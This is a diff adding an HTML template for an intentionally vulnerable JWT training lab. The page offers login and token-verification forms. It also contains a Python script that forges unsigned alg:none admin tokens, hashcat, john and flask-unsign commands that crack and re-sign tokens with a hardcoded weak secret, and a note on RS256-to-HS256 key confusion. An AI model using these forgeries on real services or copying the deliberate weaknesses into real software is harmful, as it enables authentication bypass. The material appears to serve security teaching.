@@ -1,0 +1,94 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}JWT Lab — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 06</div>
+  <h1>JWT ATTACK LAB</h1>
+  <span class="vuln-badge">WEAK SECRET</span><span class="vuln-badge" style="margin-left:.5rem">ALG:NONE BYPASS</span>
+</div>
+<div class="grid-2" style="margin-bottom:1.5rem">
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><span class="card-title">Step 1 — Get a JWT (login)</span></div>
+    <div class="card-body">
+      {% if error %}<div class="alert alert-red">{{ error }}</div>{% endif %}
+      <form method="POST" action="/jwt-login">
+        <div class="form-group"><label>USERNAME</label><input type="text" name="username" value="alice" autocomplete="off"></div>
+        <div class="form-group"><label>PASSWORD</label><input type="password" name="password" value="password1"></div>
+        <button type="submit" class="btn btn-red">GET JWT TOKEN</button>
+      </form>
+      {% if token %}
+      <hr>
+      <label>YOUR TOKEN</label>
+      <div class="code-block red" style="word-break:break-all;font-size:.7rem">{{ token }}</div>
+      <a href="/jwt-admin?token={{ token }}" class="btn btn-amber" style="margin-top:.5rem">Test /jwt-admin with this token</a>
+      {% endif %}
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><span class="card-title">Step 2 — Verify / Forge JWT</span></div>
+    <div class="card-body">
+      <form method="POST" action="/jwt-verify">
+        <div class="form-group"><label>PASTE TOKEN TO VERIFY</label><textarea name="token" rows="4" placeholder="eyJ...">{{ token or '' }}</textarea></div>
+        <button type="submit" class="btn btn-red">VERIFY TOKEN</button>
+      </form>
+      {% if verified_payload %}
+      <div class="alert alert-amber" style="margin-top:1rem">Token accepted! Payload:</div>
+      <div class="code-block amber">{{ verified_payload }}</div>
+      {% endif %}
+      {% if verify_error %}<div class="alert alert-red" style="margin-top:1rem">{{ verify_error }}</div>{% endif %}
+    </div>
+  </div>
+</div>
+<div class="card">
+  <div class="card-header"><span class="card-title">Exploit Techniques</span></div>
+  <div class="card-body">
+    <div class="grid-2">
+      <div>
+        <h3>1. alg:none Attack</h3>
+        <p>Change the algorithm to <code>none</code>, set role to <code>admin</code>, and remove the signature. The server accepts it!</p>
+        <div class="code-block red" style="font-size:.75rem"># Decode header (base64url)
+{"alg":"HS256","typ":"JWT"}
+# Modify to:
+{"alg":"none","typ":"JWT"}
+
+# Modify payload:
+{"user":"admin","role":"admin","id":1}
+
+# New token (no signature):
+base64(header).base64(payload).
+
+# Python forge script:
+import base64, json
+h = base64.urlsafe_b64encode(
+  json.dumps({"alg":"none","typ":"JWT"}).encode()
+).rstrip(b'=').decode()
+p = base64.urlsafe_b64encode(
+  json.dumps({"user":"admin","role":"admin","id":1}).encode()
+).rstrip(b'=').decode()
+print(f"{h}.{p}.")</div>
+      </div>
+      <div>
+        <h3>2. Brute-Force Weak Secret</h3>
+        <p>Secret is <code style="color:var(--red)">weakjwtsecret</code> — crackable with hashcat in seconds.</p>
+        <div class="code-block red" style="font-size:.75rem"># Using hashcat:
+hashcat -a 0 -m 16500 token.txt rockyou.txt
+
+# Using jwt-cracker (npm):
+jwt-cracker -t &lt;token&gt; -a "abcdefghij..."
+
+# Using john:
+john --wordlist=rockyou.txt jwt.txt
+
+# Once cracked — forge any payload:
+flask-unsign --sign \
+  --cookie '{"user":"admin","role":"admin"}' \
+  --secret weakjwtsecret</div>
+        <h3 style="margin-top:1rem">3. JWT Confusion (RS256→HS256)</h3>
+        <div class="code-block red" style="font-size:.75rem"># If server uses RS256, try signing with
+# the PUBLIC KEY as HMAC secret
+# Many old libraries accept this!</div>
+      </div>
+    </div>
+  </div>
+</div>
+{% endblock %}
